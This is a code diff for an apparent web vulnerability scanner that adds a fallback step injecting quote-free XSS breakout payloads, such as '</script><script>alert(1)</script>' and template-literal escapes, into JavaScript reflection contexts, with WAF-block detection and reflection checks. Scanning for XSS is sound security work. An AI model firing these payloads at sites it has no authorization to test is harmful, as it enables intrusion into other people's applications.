@@ -73,6 +73,31 @@ from .parser_utils import bs_parser as _bs_parser  # noqa: F401  (Mixin 运行�
 
 SEVERITY_ORDER = {"high": 3, "medium": 2, "low": 1, "info": 0}
 
+# Phase 262: JS reflection contexts where a target that escapes or strips
+# quote characters invalidates the normal ``alert('token')`` stamp (turning
+# it into ``alert(\'token\')`` or ``alert(token)``).  After the standard
+# candidate loop fails, one bounded retry uses a quote-free regex stamp
+# (``alert(/token/)``) on these shapes.  Keys are contexts; values are the
+# small fixed payload set worth retrying in each.
+_QUOTE_FREE_JS_FALLBACKS = {
+    "script_string_sq": (
+        "</script><script>alert(1)</script>",
+        "\\';alert(1)//",
+    ),
+    "script_string_dq": (
+        "</script><script>alert(1)</script>",
+    ),
+    "script_template": (
+        "</script><script>alert(1)</script>",
+        "${alert(1)}",
+        "`;alert(1)//",
+    ),
+    "script_block": (
+        "alert(1)",
+        "x;alert(1);//",
+    ),
+}
+
 _log = get_logger("scanner")
 
 # A small, high-yield transform combo set used when a payload is blocked.
@@ -943,6 +968,12 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 self.coverage.record_finding(url, method)
                 confirmed = True
                 break  # one confirmed finding per param is enough
+        # Phase 262: quote-escaping / quote-stripping JS contexts destroy the
+        # standard alert('token') stamp -- retry the small JS breakout set
+        # with the quote-free regex stamp before moving to the fallback layers.
+        if not confirmed and not marker_escaped and not csp_strict:
+            confirmed = self._try_quote_free_js(
+                req, url, method, params, data, param, is_body, context)
         # Phase 33: parameter position shifting (Burp-style).  WAFs often
         # guard only the parameter's ORIGINAL location (query or body).
         # When a WAF is present and nothing confirmed, re-fire the top
@@ -1412,6 +1443,62 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 self.coverage.record_finding(url, method)
                 break
 
+
+    def _try_quote_free_js(self, req, url, method, params, data, param,
+                           is_body, context):
+        """Phase 262: bounded quote-free retry for JS reflection contexts.
+
+        Targets that escape or strip ``'``/``"`` break the normal
+        ``alert('token')`` stamp even when the payload itself is executable.
+        Retry the small fixed set from ``_QUOTE_FREE_JS_FALLBACKS`` with
+        ``alert(/token/)`` -- a valid JS regex literal with no quotes -- and
+        confirm through the same semantic + payload-survival gates.
+        """
+        fallbacks = _QUOTE_FREE_JS_FALLBACKS.get(context)
+        if not fallbacks:
+            return False
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' quote-free JS stamp retry")
+        for payload in fallbacks:
+            self._check_cancel()
+            token = "xssv_" + secrets.token_hex(4)
+            variant = verifier.mark(payload, token, style="regex")
+            if token not in variant:
+                continue
+            self.coverage.record_param(url, param, in_body=is_body,
+                                       method=method,
+                                       payload_class=context,
+                                       payloads_sent=1)
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                resp = req.request(method, url, params=probe["params"],
+                                   data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            w = wafmod.detect(resp)
+            if w["waf"]:
+                with self._lock:
+                    if not self.waf_name:
+                        self.waf_name = w["waf"]
+            if w["blocked"] and w["reason"]:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v["confirmed"]:
+                continue
+            if not verifier.payload_survived(resp_text, variant):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         context, variant, ["quote_free_stamp"], v, resp,
+                         token)
+            return True
+        return False
 
     def _try_payload(self, req, url, method, params, data, param, is_body,
                      payload, context, waf_info, max_transforms_override=None,
